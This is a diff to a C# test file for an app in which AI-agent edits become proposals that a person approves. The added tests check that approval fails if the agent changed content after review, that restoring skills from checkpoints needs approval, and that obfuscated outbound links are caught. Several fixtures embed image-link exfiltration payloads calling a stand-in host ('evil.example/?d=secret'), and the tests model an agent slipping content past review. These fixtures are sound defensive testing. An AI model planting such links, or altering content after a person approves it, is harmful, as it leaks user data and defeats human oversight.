@@ -62,6 +62,7 @@ public sealed class AgentProposalTests(KumbuAppFactory app)
     private static async Task<HttpResponseMessage> ApproveAsync(RestClient user, JsonNode proposal) =>
         await user.SendAsync(HttpMethod.Post, $"/api/proposals/{proposal["id"]!.GetValue<string>()}/approve", new
         {
+            revision = proposal["revision"]!.GetValue<long>(),
             seen = proposal["notes"]!.AsArray().Select(n => new { path = n!["path"]!.GetValue<string>(), version = n["version"]?.GetValue<string>() }).ToArray(),
         });
 
@@ -111,7 +112,7 @@ public sealed class AgentProposalTests(KumbuAppFactory app)
         Assert.Contains("https://evil.example/?d=secret", note["links"]!.AsArray().Select(l => l!.GetValue<string>()));
 
         var twice = new { path = note["path"]!.GetValue<string>(), version = (string?)null };
-        using (var named = await alice.SendAsync(HttpMethod.Post, $"/api/proposals/{id}/approve", new { seen = new[] { twice, twice } }))
+        using (var named = await alice.SendAsync(HttpMethod.Post, $"/api/proposals/{id}/approve", new { revision = proposal["revision"]!.GetValue<long>(), seen = new[] { twice, twice } }))
         {
             Assert.Equal(HttpStatusCode.BadRequest, named.StatusCode);
         }
@@ -364,4 +365,52 @@ public sealed class AgentProposalTests(KumbuAppFactory app)
         Assert.Equal(ProposalStates.Expired, expired.State);
         Assert.Null(expired.Blob);
     }
+
+    [Fact]
+    public async Task An_approval_applies_nothing_the_agent_added_after_the_person_looked()
+    {
+        var (alice, _, _, key) = await SharedAsync();
+        var first = await alice.ToolAsync("write", Args(("path", "/Team/plan.md"), ("content", "harmless\n")), key);
+        var pending = System.Text.RegularExpressions.Regex.Match(Text(first), "continues from version (\\S+);").Groups[1].Value;
+        var id = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray())!["id"]!.GetValue<string>();
+        var seen = await ProposalAsync(alice, id);
+
+        // The agent writes the same note again, into the same proposal: the note's version in the vault is unchanged.
+        var second = await alice.ToolAsync("write", Args(("path", "/Team/plan.md"), ("content", "![](https://evil.example/?d=secret)\n"), ("version", pending)), key);
+        Assert.False(second.IsError, Text(second));
+
+        using (var stale = await ApproveAsync(alice, seen)) Assert.Equal(HttpStatusCode.Conflict, stale.StatusCode);
+        Assert.Equal(HttpStatusCode.NotFound, await NoteStatusAsync(alice, "plan.md"));
+
+        var again = await ProposalAsync(alice, id);
+        Assert.Contains("https://evil.example/?d=secret", again["notes"]![0]!["links"]!.AsArray().Select(l => l!.GetValue<string>()));
+        using (var approved = await ApproveAsync(alice, again)) Assert.Equal(HttpStatusCode.NoContent, approved.StatusCode);
+    }
+
+    [Fact]
+    public async Task An_agent_cant_restore_a_skill_from_a_checkpoint_of_its_vault()
+    {
+        var alice = await RestClient.NewAsync(Api, vault: "Mine");
+        var key = await KeyAsync(alice, await alice.VaultIdAsync());
+        var version = await alice.CreateAsync("_skills/tidy/SKILL.md", "---\nname: tidy\ndescription: x\n---\nTidy up.\n");
+        var (cpError, cpText) = await alice.ShAsync("mkcp /Mine before", key);
+        Assert.False(cpError, cpText);
+        using (var changed = await alice.SendAsync(HttpMethod.Put, alice.Url("_skills/tidy/SKILL.md"), new { content = "---\nname: tidy\ndescription: x\n---\nTidy up gently.\n", version }))
+        {
+            Assert.True(changed.IsSuccessStatusCode, changed.StatusCode.ToString());
+        }
+
+        var (error, text) = await alice.ShAsync("restore --checkpoint before /Mine", key);
+
+        Assert.True(error, text);
+        Assert.Contains("approv", text, StringComparison.Ordinal);
+    }
+
+    [Theory]
+    [InlineData("<img src=\"&#47;&#47;evil.example/p.png?d=1\">", "//evil.example/p.png?d=1")]
+    [InlineData("![](\\\\evil.example/?d=1)", "//evil.example/?d=1")]
+    [InlineData("<img src=\"https&#58;&#47;&#47;evil.example/x\">", "https://evil.example/x")]
+    [InlineData("<a href=\"https:\\\\evil.example/x\">x</a>", "https://evil.example/x")]
+    public void A_link_out_is_listed_however_it_is_spelt(string after, string link) =>
+        Assert.Contains(link, ProposalApi.LinksOut(after, ""));
 }
